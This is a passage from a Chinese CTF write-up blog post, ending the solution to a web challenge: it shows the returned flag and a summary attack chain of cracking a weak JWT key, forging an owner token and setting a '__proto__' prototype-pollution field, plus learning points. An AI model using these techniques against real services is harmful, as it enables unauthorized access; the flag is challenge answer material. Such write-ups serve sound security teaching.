+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">&#123;</span><br><span class="line">  &quot;unlocked&quot;: true,</span><br><span class="line">  &quot;title&quot;: &quot;一男一女 / GTA6&quot;,</span><br><span class="line">  &quot;flag&quot;: &quot;SYC&#123;I_Really_Want_To_Play_GTA6&#125;&quot;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p><img src="/images/jike-wp-77.png"></p>
+<p><strong><code>SYC&#123;I_Really_Want_To_Play_GTA6&#125;</code></strong></p>
+<p>完整攻击链：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line">JWT 弱密钥 123123</span><br><span class="line">      ↓</span><br><span class="line">伪造 uid=1 + mode=owner</span><br><span class="line">      ↓</span><br><span class="line">进入大蒜哥后台</span><br><span class="line">      ↓</span><br><span class="line">GTA6 检查 gta6_play</span><br><span class="line">      ↓</span><br><span class="line">settings.__proto__.gta6_play = true</span><br><span class="line">      ↓</span><br><span class="line">拿到 flag</span><br></pre></td></tr></table></figure>
+
+<p>知识点：</p>
+<ul>
+<li><p>JWT 三段结构、Base64URL、HS256 签名；</p>
+</li>
+<li><p>Authorization: Bearer 和 Cookie 的区别；</p>
+</li>
+<li><p>弱密钥离线爆破；</p>
+</li>
+<li><p>前端权限判断不等于后端权限；</p>
+</li>
+<li><p>JavaScript 原型链和 <strong>proto</strong> 污染；</p>
+</li>
+<li><p>黑盒测试要一次只改一个变量，先看状态码和 message。</p>
+</li>
+</ul>
+</article><div class="post-copyright"><div class="post-copyright__author"><span class="post-copyright-meta"><i class="fas fa-circle-user fa-fw"></i>文章作者: </span><span class="post-copyright-info"><a href="https://fryy13427.github.io">fryy13427</a></span></div><div class="post-copyright__type"><span class="post-copyright-meta"><i class="fas fa-square-arrow-up-right fa-fw"></i>文章链接: </span><span class="post-copyright-info"><a href="https://fryy13427.github.io/2026/11/29/jike-2026-writeup/">https://fryy13427.github.io/2026/11/29/jike-2026-writeup/</a></span></div><div class="post-copyright__notice"><span class="post-copyright-meta"><i class="fas fa-circle-exclamation fa-fw"></i>版权声明: </span><span class="post-copyright-info">本博客所有文章除特别声明外，均采用 <a href="https://creativecommons.org/licenses/by-nc-sa/4.0/" target="_blank">CC BY-NC-SA 4.0</a> 许可协议。转载请注明来源 <a href="https://fryy13427.github.io" target="_blank">听风鸣事</a>！</span></div></div><div class="tag_share"><div class="post-meta__tag-list"><a class="post-meta__tags" href="/tags/%E9%80%86%E5%90%91/">逆向</a><a class="post-meta__tags" href="/tags/CTF/">CTF</a><a class="post-meta__tags" href="/tags/Web/">Web</a><a class="post-meta__tags" href="/tags/WriteUp/">WriteUp</a></div><div class="post-share"><div class="social-share" data-image="/img/avatar.png" data-sites="facebook,x,wechat,weibo,qq"></div><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/sharejs/dist/css/share.min.css" media="print" onload="this.media='all'"><script src="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/sharejs/dist/js/social-share.min.js" defer></script></div></div><nav class="pagination-post" id="pagination"><a class="pagination-related full-width" href="/2026/11/28/isctf-2026-writeup/" title="ISCTF 2026部分题WriteUp"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-right"><div class="info-1"><div class="info-item-1">下一篇</div><div class="info-item-2">ISCTF 2026部分题WriteUp</div></div><div class="info-2"><div class="info-item-1">ISCTF 2026 高校联合安全技能挑战赛，新生赛道。下面按 Misc、Reverse、AI security 三块，记九道题的解题过程。   Misc签到：小蓝鲨学写诗 最终 flag 为：ISCTF&#123;A_Poem_For_Our_Reunion_2026&#125; 彩蛋题：小蓝鲨寻宝记（这道题忘记截图了，复现的时候发现没了就只有这样了）  前面的通过打怪得到为 Shark_Says_，然后拼接起来用于解压文本就可以得到 flag。在一个文本里面。 海报泄露我们下好附件解压出来是十张海报和一个 notice.txt，notice 里提示这一包里夹带了不该发出去的东西，开彩蛋用的钥匙也在里面，要用别的工具看。  先算一遍 MD5，看这十张图有没有重复。  十个文件只有三种哈希，cover 和 01 到 07 这八个文件完全一样，poster_09 和 poster_10 是独立的，所以后面只看这两张。 用十六进制看 poster_09，0x21 处是一个 tEXt 块，长度 0x2E，数据区是 Comment 加一个 \0，后面跟一句提示。  提示内容是 1 bit...</div></div></div></a></nav><div class="relatedPosts"><div class="headline"><i class="fas fa-thumbs-up fa-fw"></i><span>相关推荐</span></div><div class="relatedPosts-list"><a class="pagination-related" href="/2026/11/28/isctf-2026-writeup/" title="ISCTF 2026部分题WriteUp"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-11-28</div><div class="info-item-2">ISCTF 2026部分题WriteUp</div></div><div class="info-2"><div class="info-item-1">ISCTF 2026 高校联合安全技能挑战赛，新生赛道。下面按 Misc、Reverse、AI security 三块，记九道题的解题过程。   Misc签到：小蓝鲨学写诗 最终 flag 为：ISCTF&#123;A_Poem_For_Our_Reunion_2026&#125; 彩蛋题：小蓝鲨寻宝记（这道题忘记截图了，复现的时候发现没了就只有这样了）  前面的通过打怪得到为 Shark_Says_，然后拼接起来用于解压文本就可以得到 flag。在一个文本里面。 海报泄露我们下好附件解压出来是十张海报和一个 notice.txt，notice 里提示这一包里夹带了不该发出去的东西，开彩蛋用的钥匙也在里面，要用别的工具看。  先算一遍 MD5，看这十张图有没有重复。  十个文件只有三种哈希，cover 和 01 到 07 这八个文件完全一样，poster_09 和 poster_10 是独立的，所以后面只看这两张。 用十六进制看 poster_09，0x21 处是一个 tEXt 块，长度 0x2E，数据区是 Comment 加一个 \0，后面跟一句提示。  提示内容是 1 bit...</div></div></div></a><a class="pagination-related" href="/2026/10/28/vm-ti-wp/" title="关于 CTF+ 上面的一道简单 Vm 题 wp"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-10-28</div><div class="info-item-2">关于 CTF+ 上面的一道简单 Vm 题 wp</div></div><div class="info-2"><div class="info-item-1">我们下载好文件后先放在 die 里面查壳，顺便得到本题的基本信息。如图所示：由 die 我们可以清楚知道本题是需要 Linux 系统，语言是 C 等基本信息。也明确我们下一步可以到 wsl 里面去裸跑一遍获得信息。以下为裸跑得到的信息。     12345678910111213141516171819202122232425262728293031323334353637383940414243444546474849505152535455565758596061626364656667686970717273747576C:\Users\tingfeng&gt;wslroot@LAPTOP-0B5S5SS7:/mnt/c/Users/tingfeng# file /mnt/d/Vm（查看Vm文件）/mnt/d/Vm: ELF 64-bit LSB pie executable, x86-64, version 1 (SYSV), dynamically linked, interpreter /lib64/ld-linux-x86-64.so.2, BuildID[sha1...</div></div></div></a><a class="pagination-related" href="/2026/11/07/pe-buffer-conversion/" title="PE 文件缓冲区转换：FileBuffer → ImageBuffer → 新文件"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-11-07</div><div class="info-item-2">PE 文件缓冲区转换：FileBuffer → ImageBuffer → 新文件</div></div><div class="info-2"><div class="info-item-1">本文是关于将一个硬盘上面的文件读写到file buffer然后拉伸位image buffer 在变为new buffer读写到硬盘中，并且能运行的实验。 本次我用到的工具有：Visual Studio 2026、PE-bear、ImHex、dumpbin、Python 3.11。文件是由DeepSeek Harness生成的test_target32.exe靶子文件。   实验材料下载点这里下载完整实验包（约 132 KB） —— 源码 + 靶子 exe + 使用说明，想跟着做的话直接拿去用。 解压后有 4 个文件：    文件 说明    main.c 完整源码，直接能编译   test_target32.exe 本次实验用的靶子文件（120,832 字节）   test_target32_new.exe 我这边跑出来的结果（139,264 字节），用来做对比   README.txt 编译步骤、预期输出和注意事项   用法：VS 新建空项目 → 把 main.c 加进去 → 让 test_target32.exe 和程序在同一目录 → Ctrl+F5 运行，跑完就会生成 te...</div></div></div></a><a class="pagination-related" href="/2026/10/24/zhan-yi-chu-ru-men/" title="从两个 C 语言题 读懂栈：越界覆盖返回地址 与 off-by-one 死循环"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-10-24</div><div class="info-item-2">从两个 C 语言题 读懂栈：越界覆盖返回地址 与 off-by-one 死循环</div></div><div class="info-2"><div class="info-item-1">本文是入门二进制安全的学习笔记。两道均是最小化的 C 语言练习题：一道 “故意越界、精准覆盖返回地址”，一道 “off-by-one、砸中隔壁变量”。 全程使用 Visual Studio 2026（Debug &#x2F;x86）自带的调试器 与 x32dbg，把每一块栈内存、每一条汇编都亲眼看过一遍。   0. TL;DR    题一：覆盖返回地址 题二：off-by-one    越界幅度 精确算偏移，写穿到返回地址 只越界 1 个 int   落点 a [N] &#x3D; main 的返回地址槽 a [10] &#x3D; 循环变量 i 本身   后果 ret 弹出 pwn 地址 → 劫持控制流，无限打印 PWNED i 被清零 → 永远出不了循环 → 无限打印 hello world   关键工具 VS 调试器（监视 @ebp、内存窗口） x32dbg（bp feng + 内存窗口解码）   总结 栈上放着 “程序接下来去哪”，写得够远就能覆盖它 越界写的危害取决于 “写到了谁”，需要实测   1. 关于本题用的堆栈基础知识：函数的栈到底长什么样x86 下每次函数调用...</div></div></div></a><a class="pagination-related" href="/2026/11/21/msgbox-oep-injection/" title="PE 代码注入：给 exe 塞一段 MessageBoxA，再改入口点跳回 OEP"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-11-21</div><div class="info-item-2">PE 代码注入：给 exe 塞一段 MessageBoxA，再改入口点跳回 OEP</div></div><div class="info-2"><div class="info-item-1">本文是关于实现添加代码+ 改入口点 + shellcode 回跳。 简单说，就是在一个已经编译好的 exe 上，先让加载器跳到我们自己写的一段 MessageBoxA 弹窗代码，执行完再 jmp 回原来的 OEP，最后原程序照常运行。 整个过程不改源码、不重新编译：先用 x32dbg 看清楚要抄的机器码，再用 PE-bear 读节表算位置，最后用 ImHex 把字节写进去。 本次我用到的工具有：x32dbg、PE-bear、ImHex、dumpbin。文件是由DeepSeek Harness生成的msgbox_target32.exe靶子文件。   实验材料下载点这里下载完整实验包（约 92 KB） —— 靶子 exe + 改好的 exe + 源码 + 操作说明，想跟着做直接拿去用。 解压后有 4 个文件：    文件 说明    msgbox_target32.exe 本次实验用的靶子（86,528 字节，未修改的原件）   msgbox_target32实验.exe 我这边改完的结果（86,528 字节），用来对照   msgbox_target32.c 靶子源码（525 字...</div></div></div></a></div></div></div><div class="aside-content" id="aside-content"><div class="card-widget card-info text-center"><div class="avatar-img"><img src="/img/avatar.png" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="author-info-name">fryy13427</div><div class="author-info-description">欸，云朵！</div><div class="site-data"><a href="/archives/"><div class="headline">文章</div><div class="length-num">6</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">17</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">3</div></a></div><a id="card-info-btn" target="_blank" rel="noopener" href="https://github.com/fryy13427"><i class="fab fa-github"></i><span>Follow Me</span></a><div class="card-info-social-icons"><a class="social-icon" href="https://github.com/fryy13427" target="_blank" title="GitHub"><i class="fab fa-github" style="color: #24292e;"></i></a></div></div><div class="card-widget card-announcement"><div class="item-headline"><i class="fas fa-bullhorn fa-shake"></i><span>公告</span></div><div class="announcement_content">This is my Blog</div></div><div class="sticky_layout"><div class="card-widget" id="card-toc"><div class="item-headline"><i class="fas fa-stream"></i><span>目录</span><span class="toc-percentage"></span></div><div class="toc-content"><ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link" href="#%E9%80%86%E5%90%91"><span class="toc-number">1.</span> <span class="toc-text">逆向</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#needy-streamer"><span class="toc-number">1.1.</span> <span class="toc-text">needy_streamer</span></a></li></ol></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#coding-utf-8"><span class="toc-number"></span> <span class="toc-text">-*- coding: utf-8 -*-</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#Quadratic-Shadow"><span class="toc-number">0.1.</span> <span class="toc-text">Quadratic Shadow</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#sword-vm"><span class="toc-number">0.2.</span> <span class="toc-text">sword_vm</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#O-%E4%B8%8E-0-%E7%9A%84%E5%A4%8F%E6%97%A5%E5%AF%86%E8%AF%AD"><span class="toc-number">0.3.</span> <span class="toc-text">O 与 0 的夏日密语</span></a></li></ol></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#solve-chal-py"><span class="toc-number"></span> <span class="toc-text">solve_chal.py</span></a></li><li class="toc-item toc-level-1"><a class="toc-link" href="#KSA"><span class="toc-number"></span> <span class="toc-text">KSA</span></a></li><li class="toc-item toc-level-1"><a class="toc-link" href="#PRGA"><span class="toc-number"></span> <span class="toc-text">PRGA</span></a></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E9%A2%84%E7%83%AD-8-%E8%BD%AE"><span class="toc-number"></span> <span class="toc-text">预热 8 轮</span></a></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E5%86%99%E6%AD%BB%E7%9A%84%E5%AF%86%E6%96%87"><span class="toc-number"></span> <span class="toc-text">写死的密文</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E6%8B%BC%E5%88%80%E5%88%80%C2%B7%E5%B0%B1%E5%B7%AE%E4%BD%A0%E8%BF%99%E4%B8%80%E5%88%80"><span class="toc-number">0.1.</span> <span class="toc-text">拼刀刀·就差你这一刀</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Rose"><span class="toc-number">0.2.</span> <span class="toc-text">Rose</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E6%98%9F%E7%81%AF%E5%B0%BD%E5%A4%B4%E7%9A%84%E7%AC%AC25%E7%AB%99"><span class="toc-number">0.3.</span> <span class="toc-text">星灯尽头的第25站</span></a></li></ol></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#EDGES-T16-T26-PAD26-%E7%94%A8%E4%B8%8A%E9%9D%A2-IDAPython-%E5%AF%BC%E5%87%BA%E7%9A%84%E6%95%B0%E6%8D%AE%E5%A1%AB%E5%85%A5"><span class="toc-number"></span> <span class="toc-text">EDGES&#x2F;T16&#x2F;T26&#x2F;PAD26 用上面 IDAPython 导出的数据填入</span></a></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E6%8E%92%E9%99%A4%E6%8C%87%E5%90%91%E4%B8%8D%E5%8F%AF%E8%BF%9B%E5%85%A5%E6%88%BF%E9%97%B4-5-10-22-%E7%9A%84%E8%BE%B9%EF%BC%8C%E5%86%8D%E7%AD%9B%E9%87%8D%E9%87%8F%E5%90%88%E6%B3%95"><span class="toc-number"></span> <span class="toc-text">排除指向不可进入房间 5&#x2F;10&#x2F;22 的边，再筛重量合法</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#Web"><span class="toc-number">1.</span> <span class="toc-text">Web</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%A4%A7%E8%92%9C%E5%93%A5"><span class="toc-number">1.1.</span> <span class="toc-text">大蒜哥</span></a></li></ol></li></ol></div></div><div class="card-widget card-recent-post"><div class="item-headline"><i class="fas fa-history"></i><span>最新文章</span></div><div class="aside-list"><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/11/29/jike-2026-writeup/" title="极客大挑战 2026部分题WriteUp">极客大挑战 2026部分题WriteUp</a><time datetime="2026-11-29T04:00:00.000Z" title="发表于 2026-11-29 12:00:00">2026-11-29</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/11/28/isctf-2026-writeup/" title="ISCTF 2026部分题WriteUp">ISCTF 2026部分题WriteUp</a><time datetime="2026-11-28T04:00:00.000Z" title="发表于 2026-11-28 12:00:00">2026-11-28</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/11/21/msgbox-oep-injection/" title="PE 代码注入：给 exe 塞一段 MessageBoxA，再改入口点跳回 OEP">PE 代码注入：给 exe 塞一段 MessageBoxA，再改入口点跳回 OEP</a><time datetime="2026-11-21T10:10:00.000Z" title="发表于 2026-11-21 18:10:00">2026-11-21</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/11/07/pe-buffer-conversion/" title="PE 文件缓冲区转换：FileBuffer → ImageBuffer → 新文件">PE 文件缓冲区转换：FileBuffer → ImageBuffer → 新文件</a><time datetime="2026-11-07T13:00:00.000Z" title="发表于 2026-11-07 21:00:00">2026-11-07</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/10/28/vm-ti-wp/" title="关于 CTF+ 上面的一道简单 Vm 题 wp">关于 CTF+ 上面的一道简单 Vm 题 wp</a><time datetime="2026-10-27T16:00:00.000Z" title="发表于 2026-10-28 00:00:00">2026-10-28</time></div></div></div></div></div></div></main><footer id="footer"><div class="footer-other"><div class="footer-copyright"><span class="copyright">&copy;&nbsp;2026 By fryy13427</span><span class="framework-info"><span>框架 </span><a target="_blank" rel="noopener" href="https://hexo.io">Hexo 7.3.0</a><span class="footer-separator">|</span><span>主题 </span><a target="_blank" rel="noopener" href="https://github.com/jerryc127/hexo-theme-butterfly">Butterfly 5.7.0</a></span></div></div></footer></div><div id="rightside"><div id="rightside-config-hide"><button id="readmode" type="button" title="阅读模式"><i class="fas fa-book-open"></i></button><button id="darkmode" type="button" title="日间和夜间模式切换"><i class="fas fa-adjust"></i></button><button id="hide-aside-btn" type="button" title="单栏和双栏切换"><i class="fas fa-arrows-alt-h"></i></button></div><div id="rightside-config-show"><button id="rightside-config" type="button" title="设置"><i class="fas fa-cog fa-spin"></i></button><button class="close" id="mobile-toc-button" type="button" title="目录"><i class="fas fa-list-ul"></i></button><button id="go-up" type="button" title="回到顶部"><span class="scroll-percent"></span><i class="fas fa-arrow-up"></i></button></div></div><div><script src="/js/utils.js?v=5.7.0"></script><script src="/js/main.js?v=5.7.0"></script><div class="js-pjax"></div><div id="irena-mascot"><div id="irena-bubble"></div><img id="irena-img" src="/img/irena-front-open.png" alt="伊蕾娜" title="点我试试～"/></div><script src="/js/irena-mascot.js"></script><script async data-pjax src="//busuanzi.ibruce.info/busuanzi/2.3/busuanzi.pure.mini.js"></script></div></body></html>
